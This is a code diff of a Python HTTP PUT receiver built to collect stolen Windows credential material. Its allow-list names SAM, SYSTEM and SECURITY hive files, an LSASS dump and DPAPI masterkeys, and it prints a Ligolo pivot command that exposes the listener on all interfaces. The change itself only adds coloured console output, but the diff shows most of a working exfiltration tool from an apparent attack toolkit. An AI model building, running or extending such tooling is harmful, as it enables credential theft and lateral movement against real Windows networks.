@@ -14,13 +14,19 @@ CHUNK_SIZE = 64 * 1024
 ALLOWED_NAMES = {"sam", "sys", "sec", "lsass.dmp", "mk.txt"}
 
 
+def report(message, color=None):
+    if color and sys.stdout.isatty() and "NO_COLOR" not in os.environ and os.environ.get("TERM") != "dumb":
+        message = f"\033[{color}m{message}\033[0m"
+    print(message, flush=True)
+
+
 class Upload(BaseHTTPRequestHandler):
     def do_PUT(self):
         self.server.attempts += 1
         attempt = self.server.attempts
         name = self.headers.get("X-Atlas-Name", "")
         if name not in ALLOWED_NAMES:
-            print(f"Attempt {attempt}: rejected unexpected filename", flush=True)
+            report(f"Attempt {attempt}: rejected unexpected filename", "31")
             self.send_error(400, "Unexpected filename")
             return
         try:
@@ -28,7 +34,7 @@ class Upload(BaseHTTPRequestHandler):
         except ValueError:
             size = -1
         if size < 0 or size > MAX_SIZE:
-            print(f"Attempt {attempt} ({name}): rejected invalid upload size", flush=True)
+            report(f"Attempt {attempt} ({name}): rejected invalid upload size", "31")
             self.send_error(413, "Invalid upload size")
             return
         destination = Path.cwd() / name
@@ -37,7 +43,7 @@ class Upload(BaseHTTPRequestHandler):
         last_report = started
         last_percent = -10
         temporary = None
-        print(f"Attempt {attempt} ({name}): started, expecting {size:,} bytes", flush=True)
+        report(f"Attempt {attempt} ({name}): started, expecting {size:,} bytes", "33")
         self.connection.settimeout(30)
         try:
             with tempfile.NamedTemporaryFile(mode="wb", prefix=f".{name}.",
@@ -52,13 +58,13 @@ class Upload(BaseHTTPRequestHandler):
                     percent = 100 if size == 0 else received * 100 // size
                     now = time.monotonic()
                     if received == size or (percent >= last_percent + 10 and now - last_report >= 0.2) or now - last_report >= 2:
-                        print(f"Attempt {attempt} ({name}): {received:,}/{size:,} bytes ({percent}%)", flush=True)
+                        report(f"Attempt {attempt} ({name}): {received:,}/{size:,} bytes ({percent}%)", "36")
                         last_report, last_percent = now, percent
             os.replace(temporary, destination)
             if size == 0:
-                print(f"Attempt {attempt} ({name}): 0/0 bytes (100%)", flush=True)
+                report(f"Attempt {attempt} ({name}): 0/0 bytes (100%)", "36")
         except (OSError, ConnectionError) as error:
-            print(f"Attempt {attempt} ({name}): failed at {received:,}/{size:,} bytes ({error})", flush=True)
+            report(f"Attempt {attempt} ({name}): failed at {received:,}/{size:,} bytes ({error})", "31")
             try:
                 self.send_error(400, "Incomplete upload")
             except OSError:
@@ -67,22 +73,22 @@ class Upload(BaseHTTPRequestHandler):
         finally:
             if temporary is not None:
                 temporary.unlink(missing_ok=True)
-        print(f"Attempt {attempt} ({name}): saved {destination} in {time.monotonic() - started:.1f}s", flush=True)
+        report(f"Attempt {attempt} ({name}): saved {destination} in {time.monotonic() - started:.1f}s", "32")
         try:
             self.send_response(201)
             self.end_headers()
         except OSError:
-            print(f"Attempt {attempt} ({name}): sender disconnected before receiving confirmation", flush=True)
+            report(f"Attempt {attempt} ({name}): sender disconnected before receiving confirmation", "31")
             return
         self.server.received_files[name] = size
-        print(f"Attempt {attempt} ({name}): COMPLETE — HTTP 201 sent to sender", flush=True)
-        print(f"Received files ({len(self.server.received_files)}):", flush=True)
+        report(f"Attempt {attempt} ({name}): COMPLETE — HTTP 201 sent to sender", "1;32")
+        report(f"Received files ({len(self.server.received_files)}):", "1;34")
         for filename, file_size in sorted(self.server.received_files.items()):
-            print(f"  {Path.cwd() / filename}  ({file_size:,} bytes)", flush=True)
+            report(f"  {Path.cwd() / filename}  ({file_size:,} bytes)", "34")
         if {"sam", "sys", "sec"} <= self.server.received_files.keys() and not self.server.transfer_set_announced:
             self.server.transfer_set_announced = True
-            print("All 3 files received: sam, sys, sec.", flush=True)
-        print("Receiver remains open for more uploads. Press Ctrl+C to stop.", flush=True)
+            report("All 3 files received: sam, sys, sec.", "1;32")
+        report("Receiver remains open for more uploads. Press Ctrl+C to stop.", "33")
 
 
 def parse_port(text):
@@ -95,12 +101,12 @@ def parse_port(text):
 def open_server(text):
     port = parse_port(text)
     if port is None:
-        print(f"Invalid port: {text.strip()} (use 1-65535)", flush=True)
+        report(f"Invalid port: {text.strip()} (use 1-65535)", "31")
         return None
     try:
         server = HTTPServer(("127.0.0.1", port), Upload)
     except OSError as error:
-        print(f"Cannot listen on {port}: {error}", flush=True)
+        report(f"Cannot listen on {port}: {error}", "31")
         return None
     server.attempts = 0
     server.received_files = {}
@@ -121,9 +127,9 @@ def main():
     if server is None:
         return 1
     port = server.server_port
-    print(f"Receiving PUT uploads on 127.0.0.1:{port}", flush=True)
-    print(f"Ligolo: listener_add --addr 0.0.0.0:{port} --to 127.0.0.1:{port} --tcp", flush=True)
-    print("Waiting for uploads...", flush=True)
+    report(f"Receiving PUT uploads on 127.0.0.1:{port}", "1;32")
+    report(f"Ligolo: listener_add --addr 0.0.0.0:{port} --to 127.0.0.1:{port} --tcp", "34")
+    report("Waiting for uploads...", "33")
     try:
         server.serve_forever()
     finally:
@@ -135,4 +141,4 @@ if __name__ == "__main__":
     try:
         sys.exit(main())
     except (KeyboardInterrupt, EOFError):
-        print("\nStopped", flush=True)
+        report("\nStopped", "33")
